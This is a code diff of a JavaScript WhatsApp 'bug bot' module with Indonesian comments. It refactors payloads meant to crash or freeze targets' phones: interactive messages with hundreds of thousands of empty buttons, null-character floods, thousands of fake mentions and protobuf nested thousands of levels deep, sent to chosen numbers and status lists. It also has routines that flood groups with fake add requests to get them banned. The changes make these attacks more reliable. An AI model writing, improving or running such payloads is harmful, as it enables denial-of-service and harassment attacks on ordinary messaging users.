@@ -1,12 +1,8 @@
-const { proto, prepareWAMessageMedia, generateWAMessageFromContent } = require('@whiskeysockets/baileys');
+const { proto, prepareWAMessageMedia, generateWAMessageFromContent, jidNormalizedUser } = require('@whiskeysockets/baileys');
 const logger = require('../utils/logger');
-
-// JPEG 1x1 piksel yang dibundel lokal. Dipakai payload yang butuh media agar
-// tidak bergantung pada URL eksternal (mis. catbox) yang bisa mati/diblokir.
-const FALLBACK_JPEG = Buffer.from(
-  '/9j/4AAQSkZJRgABAQEAYABgAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkSEw8UHRofHh0aHBwgJC4nICIsIxwcKDcpLDAxNDQ0Hyc5PTgyPC4zNDL/2wBDAQkJCQwLDBgNDRgyIRwhMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjIyMjL/wAARCAABAAEDASIAAhEBAxEB/8QAHwAAAQUBAQEBAQEAAAAAAAAAAAECAwQFBgcICQoL/8QAtRAAAgEDAwIEAwUFBAQAAAF9AQIDAAQRBRIhMUEGE1FhByJxFDKBkaEII0KxwRVS0fAkM2JyggkKFhcYGRolJicoKSo0NTY3ODk6Q0RFRkdISUpTVFVWV1hZWmNkZWZnaGlqc3R1dnd4eXqDhIWGh4iJipKTlJWWl5iZmqKjpKWmp6ipqrKztLW2t7i5usLDxMXGx8jJytLT1NXW19jZ2uHi4+Tl5ufo6erx8vP09fb3+Pn6/8QAHwEAAwEBAQEBAQEBAQAAAAAAAAECAwQFBgcICQoL/8QAtREAAgECBAQDBAcFBAQAAQJ3AAECAxEEBSExBhJBUQdhcRMiMoEIFEKRobHBCSMzUvAVYnLRChYkNOEl8RcYGRomJygpKjU2Nzg5OkNERUZHSElKU1RVVldYWVpjZGVmZ2hpanN0dXZ3eHl6goOEhYaHiImKkpOUlZaXmJmaoqOkpaanqKmqsrO0tba3uLm6wsPExcbHyMnK0tPU1dbX2Nna4uPk5ebn6Onq8vP09fb3+Pn6/9oADAMBAAIRAxEAPwD3+iiigD//2Q==',
-  'base64'
-);
+const { sleep } = require('../utils/helper');
+const { FALLBACK_JPEG, getMedia } = require('./media');
+const { relayContent, relayStatusMention, withRaisedProtoLimits } = require('./transport');
 
 /**
  * Fungsi pengirim pesan teks 'hai' ke target JID
@@ -21,563 +17,614 @@ async function sendHai(sock, targetJid) {
   const jid = targetJid.includes('@') ? targetJid : `${targetJid}@s.whatsapp.net`;
   await sock.sendMessage(jid, { text: "hai" });
   logger.info('PAYLOAD', `Message 'hai' delivered to target ${jid}`);
-  return true;
+  return 1;
 }
-async function banngb(sock, target) {
-    if (!target.endsWith("@g.us")) throw new Error('@g.us server required');
 
-    const resolveJid = function(raw) {
-        let s = String(raw || '').trim();
-        if (s.includes('@')) return s;
-        return s.replace(/\D/g, '') + '@s.whatsapp.net';
-    };
-
-    const jids = (Array.isArray(target) ? target : [target])
-        .map(resolveJid)
-        .filter(function(j) { return j.length > 15; });
-
-    if (!jids.length) throw new Error('No valid JIDs');
-
-    for (let i = 0; i < jids.length; i++) {
-        const group = jids[i];
-
-        try {
-            await sock.groupParticipantsUpdate(group, ["13135550002@s.whatsapp.net"], "add");
-        } catch (_) {}
-
-        try {
-            await sock.groupParticipantsUpdate(group, ['971500000000@s.whatsapp.net'], 'add');
-        } catch (_) {}
-
-        try {
-            await sock.sendPresenceUpdate('composing', group);
-        } catch (_) {}
-
-        try {
-            const fakeNumbers = Array.from({ length: 100 }, () => {
-                return Math.floor(Math.random() * 9000000000000) + 1000000000000 + '@s.whatsapp.net';
-            });
-            for (const fakeJid of fakeNumbers) {
-                await sock.groupParticipantsUpdate(group, [fakeJid], 'add').catch(() => {});
-                await new Promise(r => setTimeout(r, 30));
-            }
-            await sock.sendMessage(group, { text: `lawik malah ke ban` }).catch(() => {});
-        } catch (_) {}
-    }
+function fakeMentionedJids(count) {
+  return Array.from({ length: count }, () =>
+    "1" + Math.floor(Math.random() * 9000000) + "@s.whatsapp.net"
+  );
 }
-async function rorrr(sock, target) {
-    const code = "\u200C" + "\u200D" + "\u200B" + "\u200A" + "\u0000" + "\x930" + "\u500B";
-    const repeat = 1000000;
 
-    const msg = {
-        groupStatusMessageV2: {
-            message: {
-                interactiveMessage: {
-                    body: {
-                        text: "damnnn",
-                        display_text: "\u200C"
-                    },
-                    nativeFlowInfo: {
-                        name: "single_select",
-                        paramsJson: JSON.stringify({
-                            icon: "document",
-                            title: "Thats?!",
-                            sections: Array.from({ length: 505555 }, () => ({}))
-                        })
-                    },
-                    nativeFlowMessage: {
-                        buttons: Array.from({ length: 500000 }, () => ({}))
-                    }
-                }
-            }
-        }
-    };
-
-    await sock.relayMessage(target, msg, {});
+function resolveUserJid(raw) {
+  const value = String(raw || '').trim();
+  if (value.includes('@')) return value;
+  return value.replace(/\D/g, '') + '@s.whatsapp.net';
 }
-async function imagedelay(sock, target) {
-  await sock.relayMessage(target, {
-    imageMessage: {
-      url: "https://mmg.whatsapp.net/v/t62.7118-24/11734305_1146343427248320_5755164235907100177_n.enc?ccb=11-4&oh=01_Q5Aa1gFrUIQgUEZak-dnStdpbAz4UuPoih7k2VBZUIJ2p0mZiw&oe=6869BE13&_nc_sid=5e03e0&mms3=true",
-      mimetype: "image/jpeg",
-      fileSha256: "2eqLffA9IMphTt+iMq8k5QrWjpXajm8ZqJA9kk5JbDg=",
-      fileLength: 9999,
-      height: 9999,
-      width: 9999,
-      mediaKey: "buzeJOfJk4y1ysNjb3uozC2pLy9041H4pNx+FNKRWLc=",
-      fileEncSha256: "aGfmY0rHUSe1eBmt1vkewywDKjUmnRjng3DfLhUMYAc=",
-      directPath: "/v/t62.7118-24/680663126_970396275464454_6182359723749650012_n.enc?ccb=11-4&oh=01_Q5Aa4QGQLAh643XxIBrTHKJVswbNCRzYyckUeMHcyRCE74uPPw&oe=6A12ED53&_nc_sid=5e03e0",
-      mediaKeyTimestamp: "1776937541",
-      jpegThumbnail: null,
-      caption: "slashh-nocther.com" + "\u0000".repeat(450000),
-      scansSidecar: "pDwqT9IYsTrggiHldJAKrJuoOn7Knn7f2LjPxVpwnhWHFTT0b83iwQ==",
-      scanLengths: [
-        9999999999999999999,
-        9999999999999999999,
-        9999999999999999999,
-        9999999999999999999
-      ],
-      midQualityFileSha256: "zBHV83UQlILLcv3tAwnwaSk4FqEkZho3YKidG64duT0=",
-      contextInfo: {
-        mentionedJid: Array.from({ length: 2000 }, () =>
-          "1" + Math.floor(Math.random() * 9000000) + "@s.whatsapp.net"
-        ),
-        forwardingScore: 999999999,
-        isForwarded: true
-      }
-    }
-  }, {});
 
-  await sock.relayMessage(target, {
-    interactiveMessage: {
-      header: {
-        title: "Espire Reds Nocther" + "ꦾ࣯".repeat(30000),
-        hasMediaAttachment: true,
-        documentMessage: {
-          url: "https://mmg.whatsapp.net/v/t62.7119-24/583550661_2366231810527044_2211533771736792774_n.enc?ccb=11-4&oh=01_Q5Aa4gE54f2r8LoDblReCmtq2DnGP-mSrNd-omujIcrP313Vlg&oe=6A3DBD88&_nc_sid=5e03e0&mms3=true",
-          mimetype: "application/pdf",
-          fileSha256: "7rOXceVPuGvMTfHN7VXURYOQV2ZmzxQ4xZ6cLM2JNPA=",
-          fileLength: 999999999,
-          pageCount: 1000,
-          mediaKey: "oohdpzQ3uCjBvJWx+2VmRj4bWsCiTvrpUftezu27bs4=",
-          fileName: "MakLo.pdf",
-          fileEncSha256: "IT6Goux9voqfI50TST8rtFY9iVmxZenRz55JXZpAR2g=",
-          directPath: "/v/t62.7119-24/583550661_2366231810527044_2211533771736792774_n.enc?ccb=11-4&oh=01_Q5Aa4gE54f2r8LoDblReCmtq2DnGP-mSrNd-omujIcrP313Vlg&oe=6A3DBD88&_nc_sid=5e03e0",
-          mediaKeyTimestamp: "1779839963",
-          thumbnailDirectPath: "/v/t62.36145-24/705860036_1320514133375133_5228808273876536402_n.enc?ccb=11-4&oh=01_Q5Aa4gFkVLVWUFlX-Jk7uj1PdsnY5lmVp4lWmmQYdHkPsFhTUQ&oe=6A3DAF40&_nc_sid=5e03e0",
-          thumbnailSha256: "xK2z7ScS2wSQDxLVfdZ5e1BpIe+GsTv8KaVGAfufqjY=",
-          thumbnailEncSha256: "2N98oiJb8xii+D/KYAuHRq7Mg/8OIHFXNZQ5py4g9fM=",
-          jpegThumbnail: null,
-          thumbnailHeight: 999,
-          thumbnailWidth: 999
-        }
-      },
-      body: {
-        text: "noctmodz.videy.co" + "\u0000".repeat(450000)
-      },
-      contextInfo: {
-        mentionedJid: Array.from({ length: 2000 }, () =>
-          "1" + Math.floor(Math.random() * 9000000) + "@s.whatsapp.net"
-        ),
-        forwardingScore: 999999999,
-        isForwarded: true
-      }
-    }
-  }, {});
-}
-async function ForceVideo(sock, target) {
-  const videoExfold = {
-    url: "https://mmg.whatsapp.net/o1/v/t24/f2/m238/AQMjSEi_8Zp9a6pql7PK_-BrX1UOeYSAHz8-80VbNFep78GVjC0AbjTvc9b7tYIAaJXY2dzwQgxcFhwZENF_xgII9xpX1GieJu_5p6mu6g?ccb=9-4&oh=01_Q5Aa4AFwtagBDIQcV1pfgrdUZXrRjyaC1rz2tHkhOYNByGWCrw&oe=69F4950B&_nc_sid=e6ed6c&mms3=true",
-    mimetype: "video/mp4",
-    fileSha256: "SQaAMc2EG0lIkC2L4HzitSVI3+4lzgHqDQkMBlczZ78=",
-    fileEncSha256: "l5rU8A0WBeAe856SpEVS6r7t2793tj15PGq/vaXgr5E=",
-    mediaKey: "UaQA1Uvk+do4zFkF3SJO7/FdF3ipwEexN2Uae+lLA9k=",
-    directPath: "/o1/v/t24/f2/m238/AQMjSEi_8Zp9a6pql7PK_-BrX1UOeYSAHz8-80VbNFep78GVjC0AbjTvc9b7tYIAaJXY2dzwQgxcFhwZENF_xgII9xpX1GieJu_5p6mu6g?ccb=9-4&oh=01_Q5Aa4AFwtagBDIQcV1pfgrdUZXrRjyaC1rz2tHkhOYNByGWCrw&oe=69F4950B&_nc_sid=e6ed6c",
-    fileLength: "10610",
-    mediaKeyTimestamp: "1775044724"
-  };
-
-  const TAGS = [
-    [0xBA, 0x03],
-    [0xD2, 0x04],
-    [0xAA, 0x02],
-  ];
-
-  const encodeVarint = function(n) {
-    var buf = [];
-    while (n >= 0x80) {
-      buf.push((n & 0x7f) | 0x80);
-      n >>>= 7;
-    }
-    buf.push(n);
-    return Buffer.from(buf);
-  };
-
-  const wrapLd = function(tag, data) {
-    return Buffer.concat([Buffer.from(tag), encodeVarint(data.length), data]);
-  };
-
-  const basePayload = proto.Message.encode(
-    proto.Message.fromObject({ videoMessage: videoExfold })
-  ).finish();
-
-  const inflate = function(tag, depth) {
-    var buf = basePayload;
-    for (var i = 0; i < depth; i++) {
-      buf = wrapLd(tag, wrapLd([0x0A], buf));
-    }
-    return buf;
-  };
-
-  const resolveJid = function(raw) {
-    var s = String(raw || '').trim();
-    if (s.includes('@')) return s;
-    return s.replace(/\D/g, '') + '@s.whatsapp.net';
-  };
-
-  const jids = (Array.isArray(target) ? target : [target])
-    .map(resolveJid)
-    .filter(function(j) { return j.length > 15; });
-
-  if (!jids.length) return;
-
-  var MAX_BATCH = 5;
-  var DELAY_MS = 5000;
-  var totalSent = 0;
-
-  for (var offset = 0; offset < jids.length; offset += MAX_BATCH) {
-    var chunk = jids.slice(offset, offset + MAX_BATCH);
-    var isFirst = offset === 0;
-
-    if (!isFirst) {
-      await new Promise(function(r) { setTimeout(r, DELAY_MS); });
-    }
-
-    var idx = Math.floor(offset / MAX_BATCH) + 1;
-    var suffix = idx > 1 ? ('-' + idx) : '';
-    var msgId = 'RayzethVideo' + Date.now().toString(36).toUpperCase() + suffix;
-
-    for (var ti = 0; ti < TAGS.length; ti++) {
-      var tag = TAGS[ti];
-      var payload = null;
-
-      for (var depth = 5000; depth >= 2000 && !payload; depth -= 400) {
-        try {
-          var decoded = proto.Message.decode(inflate(tag, depth));
-          proto.Message.encode(decoded).finish();
-          payload = decoded;
-        } catch (_) {}
-      }
-
-      if (!payload) continue;
-
-      await sock.relayMessage('status@broadcast', payload, {
-        messageId: msgId,
-        statusJidList: chunk,
-        additionalNodes: [{
-          tag: 'meta',
-          attrs: {},
-          content: [{
-            tag: 'mentioned_users',
-            attrs: {},
-            content: chunk.map(function(jid) {
-              return { tag: 'to', attrs: { jid: jid }, content: [] };
-            })
-          }]
-        }]
-      });
-
-      totalSent++;
-    }
-  }
-}
-async function CosmicTr4sh(sock, target) {
+function normalizeJidForCompare(raw) {
+  if (!raw) return '';
+  const value = String(raw).trim();
+  if (!value) return '';
   try {
-    const repetition = 500000;
-    const char = "\u5000".repeat(25000) + "\u0000".repeat(25000);
-    const msg = {
+    return jidNormalizedUser(value);
+  } catch (_) {
+    return value.replace(/:\d+@/, '@');
+  }
+}
+
+// Cache verifikasi admin per socket; loop 100x tidak perlu memanggil
+// groupMetadata 100 kali untuk grup yang sama.
+const GROUP_ADMIN_CACHE_TTL_MS = 60 * 1000;
+const groupAdminCache = new WeakMap();
+
+const GROUP_ADD_LIMIT = (() => {
+  const parsed = parseInt(process.env.PAYLOAD_GROUP_ADD_LIMIT, 10);
+  return Number.isFinite(parsed) && parsed > 0 ? parsed : 20;
+})();
+
+async function assertGroupAdmin(sock, group) {
+  if (!sock || typeof sock.groupMetadata !== 'function') {
+    throw new Error('groupMetadata tidak tersedia untuk verifikasi admin');
+  }
+
+  let perSocket = groupAdminCache.get(sock);
+  if (!perSocket) {
+    perSocket = new Map();
+    groupAdminCache.set(sock, perSocket);
+  }
+
+  const cached = perSocket.get(group);
+  if (cached && cached.expiresAt > Date.now()) {
+    if (!cached.isAdmin) {
+      throw new Error('Sender bukan admin grup; payload grup dibatalkan.');
+    }
+    return cached.metadata;
+  }
+
+  let metadata;
+  try {
+    metadata = await sock.groupMetadata(group);
+  } catch (err) {
+    throw new Error(`Gagal verifikasi admin grup: ${err.message}`);
+  }
+
+  const selfIds = new Set(
+    [
+      sock.user?.id,
+      sock.user?.lid,
+      sock.authState?.creds?.me?.id,
+      sock.authState?.creds?.me?.lid,
+    ]
+      .map(normalizeJidForCompare)
+      .filter(Boolean)
+  );
+
+  const participants = Array.isArray(metadata?.participants)
+    ? metadata.participants
+    : [];
+  const me = participants.find((participant) =>
+    [participant.id, participant.phoneNumber, participant.lid]
+      .map(normalizeJidForCompare)
+      .some((id) => id && selfIds.has(id))
+  );
+  const isAdmin = Boolean(
+    me && (me.admin === 'admin' || me.admin === 'superadmin')
+  );
+
+  perSocket.set(group, {
+    isAdmin,
+    metadata,
+    expiresAt: Date.now() + GROUP_ADMIN_CACHE_TTL_MS,
+  });
+
+  if (!isAdmin) {
+    throw new Error('Sender bukan admin grup; payload grup dibatalkan.');
+  }
+
+  return metadata;
+}
+
+// ---------------------------------------------------------------------------
+// FREEZE HOME (rorrr)
+// Payload statis; template dibuat sekali lalu dipakai ulang.
+// ---------------------------------------------------------------------------
+let rorrrTemplate = null;
+
+function buildRorrrTemplate() {
+  if (rorrrTemplate) return rorrrTemplate;
+
+  rorrrTemplate = {
+    groupStatusMessageV2: {
+      message: {
+        interactiveMessage: {
+          body: {
+            text: "damnnn",
+            display_text: "\u200C",
+          },
+          nativeFlowInfo: {
+            name: "single_select",
+            paramsJson: JSON.stringify({
+              icon: "document",
+              title: "Thats?!",
+              sections: Array.from({ length: 505555 }, () => ({})),
+            }),
+          },
+          nativeFlowMessage: {
+            buttons: Array.from({ length: 500000 }, () => ({})),
+          },
+        },
+      },
+    },
+  };
+
+  return rorrrTemplate;
+}
+
+async function rorrr(sock, target) {
+  await relayContent(sock, target, buildRorrrTemplate());
+  return 1;
+}
+
+// ---------------------------------------------------------------------------
+// DELAY HARD (imagedelay)
+// Media diambil dari aset lokal dan diunggah ulang; tidak ada URL expired.
+// ---------------------------------------------------------------------------
+async function imagedelay(sock, target) {
+  const [imageUpload, documentUpload] = await Promise.all([
+    getMedia(sock, 'image'),
+    getMedia(sock, 'document'),
+  ]);
+
+  const imageMessage = {
+    ...imageUpload.imageMessage,
+    width: 9999,
+    height: 9999,
+    caption: "slashh-nocther.com" + "\u0000".repeat(450000),
+    scansSidecar: "pDwqT9IYsTrggiHldJAKrJuoOn7Knn7f2LjPxVpwnhWHFTT0b83iwQ==",
+    scanLengths: [
+      9999999999999999999,
+      9999999999999999999,
+      9999999999999999999,
+      9999999999999999999,
+    ],
+    midQualityFileSha256: "zBHV83UQlILLcv3tAwnwaSk4FqEkZho3YKidG64duT0=",
+    contextInfo: {
+      mentionedJid: fakeMentionedJids(2000),
+      forwardingScore: 999999999,
+      isForwarded: true,
+    },
+  };
+
+  await relayContent(sock, target, { imageMessage });
+
+  const interactiveMessage = {
+    header: {
+      title: "Espire Reds Nocther" + "ꦾ࣯".repeat(30000),
+      hasMediaAttachment: true,
+      documentMessage: {
+        ...documentUpload.documentMessage,
+        pageCount: 1000,
+      },
+    },
+    body: {
+      text: "noctmodz.videy.co" + "\u0000".repeat(450000),
+    },
+    contextInfo: {
+      mentionedJid: fakeMentionedJids(2000),
+      forwardingScore: 999999999,
+      isForwarded: true,
+    },
+  };
+
+  await relayContent(sock, target, { interactiveMessage });
+  return 2;
+}
+
+// ---------------------------------------------------------------------------
+// CRASH NO CLICK (ForceVideo)
+// Nested payload butuh limit rekursi protobuf di atas 100. Tanpa itu
+// proto.Message.decode selalu gagal dan tidak ada satu pun relay terkirim.
+// ---------------------------------------------------------------------------
+const FORCE_VIDEO_TAGS = [
+  [0xBA, 0x03],
+  [0xD2, 0x04],
+  [0xAA, 0x02],
+];
+
+const FORCE_VIDEO_DEPTHS = [];
+for (let depth = 5000; depth >= 100; depth -= 400) {
+  FORCE_VIDEO_DEPTHS.push(depth);
+}
+
+const forceVideoCache = new WeakMap(); // sock -> { mediaTag, payloads }
+
+function encodeVarint(n) {
+  const buf = [];
+  while (n >= 0x80) {
+    buf.push((n & 0x7f) | 0x80);
+    n >>>= 7;
+  }
+  buf.push(n);
+  return Buffer.from(buf);
+}
+
+function wrapLd(tag, data) {
+  return Buffer.concat([Buffer.from(tag), encodeVarint(data.length), data]);
+}
+
+async function buildForceVideoPayloads(videoMessage) {
+  const basePayload = proto.Message.encode(
+    proto.Message.fromObject({ videoMessage })
+  ).finish();
+
+  const inflate = (tag, depth) => {
+    let buf = basePayload;
+    for (let i = 0; i < depth; i++) {
+      buf = wrapLd(tag, wrapLd([0x0A], buf));
+    }
+    return buf;
+  };
+
+  const payloads = [];
+
+  for (const tag of FORCE_VIDEO_TAGS) {
+    let decodedPayload = null;
+
+    for (const depth of FORCE_VIDEO_DEPTHS) {
+      try {
+        const candidate = proto.Message.decode(inflate(tag, depth));
+        proto.Message.encode(candidate).finish();
+        decodedPayload = candidate;
+        break;
+      } catch (_) {
+        // Coba depth berikutnya; stack limit tiap runtime bisa berbeda.
+      }
+    }
+
+    if (decodedPayload) {
+      payloads.push(decodedPayload);
+    }
+  }
+
+  return payloads;
+}
+
+async function ForceVideo(sock, target) {
+  const jids = (Array.isArray(target) ? target : [target])
+    .map(resolveUserJid)
+    .filter((jid) => jid.length > 15);
+
+  if (!jids.length) return 0;
+
+  const MAX_BATCH = 5;
+  const DELAY_MS = 5000;
+
+  const videoUpload = await getMedia(sock, 'video');
+  const videoMessage = videoUpload.videoMessage;
+  const mediaTag = `${videoMessage.url || ''}|${videoMessage.fileLength || ''}|${videoMessage.mediaKeyTimestamp || ''}`;
+
+  let cached = forceVideoCache.get(sock);
+  if (!cached || cached.mediaTag !== mediaTag) {
+    const payloads = await withRaisedProtoLimits(() =>
+      buildForceVideoPayloads(videoMessage)
+    );
+    cached = { mediaTag, payloads };
+    forceVideoCache.set(sock, cached);
+  }
+
+  if (!cached.payloads.length) {
+    throw new Error('ForceVideo: tidak ada payload yang lolos encode protobuf');
+  }
+
+  let totalSent = 0;
+
+  for (let offset = 0; offset < jids.length; offset += MAX_BATCH) {
+    const chunk = jids.slice(offset, offset + MAX_BATCH);
+    const idx = Math.floor(offset / MAX_BATCH) + 1;
+
+    if (idx > 1) {
+      await sleep(DELAY_MS);
+    }
+
+    const suffix = idx > 1 ? `-${idx}` : '';
+    const msgId = 'RayzethVideo' + Date.now().toString(36).toUpperCase() + suffix;
+
+    for (const payload of cached.payloads) {
+      // Limit rekursi hanya dinaikkan saat encode/relay payload ini,
+      // tidak selama jeda antar batch.
+      await withRaisedProtoLimits(() =>
+        relayStatusMention(sock, target, payload, {
+          messageId: msgId,
+          statusJidList: chunk,
+          mentionedJids: chunk,
+        })
+      );
+      totalSent++;
+    }
+  }
+
+  return totalSent;
+}
+
+// ---------------------------------------------------------------------------
+// CRASH INVISIBLE (CosmicTr4sh)
+// Field repeated (buttons) harus array; dulu string sehingga perilakunya
+// bergantung pada coercion internal protobuf.
+// ---------------------------------------------------------------------------
+let cosmicParts = null;
+
+function getCosmicParts() {
+  if (cosmicParts) return cosmicParts;
+
+  const repetition = 500000;
+  const buttons = Array.from({ length: repetition }, () => ({}));
+  const char = "\u5000".repeat(25000) + "\u0000".repeat(25000);
+
+  cosmicParts = {
+    buttons,
+    char,
+    secondMessage: {
       groupStatusMessageV2: {
         message: {
           messageContextInfo: {
-            deviceListMetadata: {}, 
-            deviceListMetadataVersion: 2
-          }, 
+            deviceListMetadata: {},
+            deviceListMetadataVersion: 2,
+          },
           interactiveMessage: {
             body: {
-              text: char
-            }, 
-            nativeFlowMessage: {
-              buttons: Array.from({ length: repetition }, () => ({}))
-            }
-          }
-        }
-      }
-    };
-    
-    await sock.relayMessage(target, {
-      groupStatusMessageV2: {
-        message: {
-          interactiveMessage: {
-            header: {
-              locationMessage: {
-                degreesLatitude: 0,
-                degreesLongitude: 0
-              }, 
-              hasMediaAttachment: true
-            }, 
-            body: { text: "!" }, 
-            nativeFlowMessage: {
-              buttons: "\x91".repeat(repetition)
+              text: char,
             },
-            contextInfo: {
-              participant: target, 
-              mentionedJid: ["13135550002@s.whatsapp.net", target], 
-              isForwarded: true
-            }
-          }
-        }
-      }
-    }, { noSyncSelf: true });
-    await new Promise((r) => setTimeout(r, 1800));  
-    await sock.relayMessage(target, msg, { noSyncSelf: true });
-  } catch (err) {
-    console.log("error jir: ", err);
-  }
+            nativeFlowMessage: {
+              buttons,
+            },
+          },
+        },
+      },
+    },
+  };
+
+  return cosmicParts;
 }
+
+async function CosmicTr4sh(sock, target) {
+  const { buttons, secondMessage } = getCosmicParts();
+
+  await relayContent(sock, target, {
+    groupStatusMessageV2: {
+      message: {
+        interactiveMessage: {
+          header: {
+            locationMessage: {
+              degreesLatitude: 0,
+              degreesLongitude: 0,
+            },
+            hasMediaAttachment: true,
+          },
+          body: { text: "!" },
+          nativeFlowMessage: {
+            buttons,
+          },
+          contextInfo: {
+            participant: target,
+            mentionedJid: ["13135550002@s.whatsapp.net", target],
+            isForwarded: true,
+          },
+        },
+      },
+    },
+  });
+
+  await sleep(1800);
+  await relayContent(sock, target, secondMessage);
+  return 2;
+}
+
+// ---------------------------------------------------------------------------
+// BANNED GROUP (banngb1) & BANNED GROUP V2 (groupBanss)
+// Operasi grup hanya dijalankan kalau sender benar-benar admin. Tanpa cek
+// admin, payload lama bisa mengirim ribuan request yang pasti ditolak dan
+// justru membahayakan akun sender.
+// ---------------------------------------------------------------------------
 async function banngb1(sock, target) {
-    if (!target.endsWith("@g.us")) throw new Error('@g.us server required');
+  if (!sock || typeof sock.groupParticipantsUpdate !== 'function') {
+    throw new Error('groupParticipantsUpdate tidak tersedia');
+  }
 
-    const resolveJid = function(raw) {
-        let s = String(raw || '').trim();
-        if (s.includes('@')) return s;
-        return s.replace(/\D/g, '') + '@s.whatsapp.net';
-    };
+  const jids = (Array.isArray(target) ? target : [target])
+    .map(resolveUserJid)
+    .filter((jid) => jid.endsWith('@g.us') && jid.length > 15);
 
-    const jids = (Array.isArray(target) ? target : [target])
-        .map(resolveJid)
-        .filter(function(j) { return j.length > 15; });
+  if (!jids.length) throw new Error('Target grup (@g.us) tidak valid');
 
-    if (!jids.length) throw new Error('No valid JIDs');
+  let updateOk = 0;
+  let updateError = null;
+  let textSent = 0;
 
-    for (let i = 0; i < jids.length; i++) {
-        const group = jids[i];
-
-        try {
-            await sock.groupParticipantsUpdate(group, ["13135550002@s.whatsapp.net"], "add");
-        } catch (_) {}
-
-        try {
-            await sock.groupParticipantsUpdate(group, ['971500000000@s.whatsapp.net'], 'add');
-        } catch (_) {}
-
-        try {
-            await sock.sendPresenceUpdate('composing', group);
-        } catch (_) {}
-
-        try {
-            const fakeNumbers = Array.from({ length: 100 }, () => {
-                return Math.floor(Math.random() * 9000000000000) + 1000000000000 + '@s.whatsapp.net';
-            });
-            for (const fakeJid of fakeNumbers) {
-                await sock.groupParticipantsUpdate(group, [fakeJid], 'add').catch(() => {});
-                await new Promise(r => setTimeout(r, 30));
-            }
-            await sock.sendMessage(group, { text: `lawik malah ke ban` }).catch(() => {});
-        } catch (_) {}
-    }
-}
-async function SelatanArea(sock, target) {
-const message1 = "\u0000".repeat(999999);
-const message2 = "\u200B".repeat(999999);
-const message3 = "\u300B".repeat(99999);
-
-const msg = {
-interactiveMessage: {
-body: { text: "Area Selatan" + message2 },
-footer: { text: "Meta_AI" + message1 },
-nativeFlowMessage: {
-buttons: [
-{
-name: "cta_call",
-buttonParamsJson: JSON.stringify({
-display_text: message1,
-phone_number: "0".repeat(99999) + "+" + "0".repeat(99999)
-})
-},
-{
-name: "cta_url",
-buttonParamsJson: JSON.stringify({
-display_text: message1 + message2,
-url: "https://t.me/caell_Reals07" + message1
-})
-},
-{
-name: "quick_reply",
-buttonParamsJson: JSON.stringify({
-display_text: message3,
-id: message3 + message1
-})
-}
-]
-}
-}
-};
-
-const msg1 = {
-groupStatusMessageV2: {
-message: {
-interactiveResponseMessage: {
-body: {
-text: "Selatan Area" + message2,
-format: "DEFAULT"
-},
-nativeFlowResponseMessage: {
-name: "cta_url",
-paramsJson: `{"flow_cta":"${message1 + message2}"}`,
-},
-disappearingMode: {
-initiator: "CHANGED_IN_CHAT",
-trigger: message2 + "\n" + message3
-}
-}
-}
-}
-};
-
-const msg2 = {
-groupStatusMessageV2: {
-message: {
-interactiveResponseMessage: {
-body: {
-text: "Selatan" + message3,
-format: "DEFAULT"
-},
-nativeFlowResponseMessage: {
-name: "cta_url",
-paramsJson: `{"flow_cta":"${message1 + message2 + message3}"}`,
-url: "https://mmg.whatsapp.net" + message1,
-merchantUrl: "t.me/caell_Reals07" + message2,
-version: 999999999
-},
-disappearingMode: {
-initiator: "CHANGED_IN_CHAT",
-trigger: "CHAT_SETTING" + message1
-},
-contextInfo: {
-stickerMessage: {
-paymentInviteMessage: {
-serviceType: 999999999,
-expiryTimestamp: Date.now() + 999999999999999
-}
-}
-}
-}
-}
-}
-};
-
-await sock.relayMessage(target, msg, {});
-await sock.relayMessage(target, msg1, {});
-await sock.relayMessage(target, msg2, {});
-}
-
-async function groupBanss(sock, target) {
-    if (!target.endsWith("@g.us")) {
-        throw new Error("@g.us server required");
+  const tryUpdate = async (group, participants) => {
+    try {
+      await sock.groupParticipantsUpdate(group, participants, "add");
+      updateOk++;
+    } catch (err) {
+      updateError = err;
     }
-    const LIDNUMBER = [
-        "447400000000@s.whatsapp.net",
-        "61400000000@s.whatsapp.net",
-        "6281234567890@s.whatsapp.net",
-        "6287873499996@s.whatsapp.net",
-        "6285655555555@s.whatsapp.net",
-        "6289876543210@s.whatsapp.net",
-        "6281111111111@s.whatsapp.net",
-        "6282222222222@s.whatsapp.net",
-        "6283333333333@s.whatsapp.net",
-        "6284444444444@s.whatsapp.net",
-        "6285555555555@s.whatsapp.net",
-        "6286666666666@s.whatsapp.net",
-        "6280000000000@s.whatsapp.net",
-        "14155552671@s.whatsapp.net",
-        "447400000000@s.whatsapp.net",
-        "61400000000@s.whatsapp.net",
-        "6281234567890@s.whatsapp.net",
-        "6287873499996@s.whatsapp.net",
-        "6285655555555@s.whatsapp.net",
-        "6289876543210@s.whatsapp.net",
-        "6281111111111@s.whatsapp.net",
-        "6282222222222@s.whatsapp.net",
-        "6283333333333@s.whatsapp.net",
-        "6284444444444@s.whatsapp.net",
-        "6285555555555@s.whatsapp.net",
-        "6286666666666@s.whatsapp.net",
-        "6287777777777@s.whatsapp.net",
-        "6288888888888@s.whatsapp.net",
-        "6289999999999@s.whatsapp.net",
-        "6281000000001@s.whatsapp.net",
-        "6281000000002@s.whatsapp.net",
-        "6281000000003@s.whatsapp.net",
-        "6280000000000@s.whatsapp.net",
-        "14155552671@s.whatsapp.net",
-        "447400000000@s.whatsapp.net",
-        "61400000000@s.whatsapp.net",
-        "6281234567890@s.whatsapp.net",
-        "6287873499996@s.whatsapp.net",
-        "6285655555555@s.whatsapp.net",
-        "6289876543210@s.whatsapp.net",
-        "6281111111111@s.whatsapp.net",
-        "6282222222222@s.whatsapp.net",
-        "6283333333333@s.whatsapp.net",
-        "6284444444444@s.whatsapp.net",
-        "6285555555555@s.whatsapp.net",
-        "6286666666666@s.whatsapp.net",
-        "6287777777777@s.whatsapp.net",
-        "6288888888888@s.whatsapp.net",
-        "6289999999999@s.whatsapp.net",
-        "6281000000001@s.whatsapp.net",
-        "6281000000002@s.whatsapp.net",
-        "6281000000003@s.whatsapp.net",
-        "6281000000004@s.whatsapp.net",
-        "6281000000005@s.whatsapp.net",
-        "6282000000001@s.whatsapp.net",
-        "6282000000002@s.whatsapp.net",
-        "6282000000003@s.whatsapp.net",
-        "6282000000004@s.whatsapp.net",
-        "6282000000005@s.whatsapp.net",
-        "6283000000001@s.whatsapp.net",
-        "6283000000002@s.whatsapp.net",
-        "6283000000003@s.whatsapp.net",
-        "6283000000004@s.whatsapp.net",
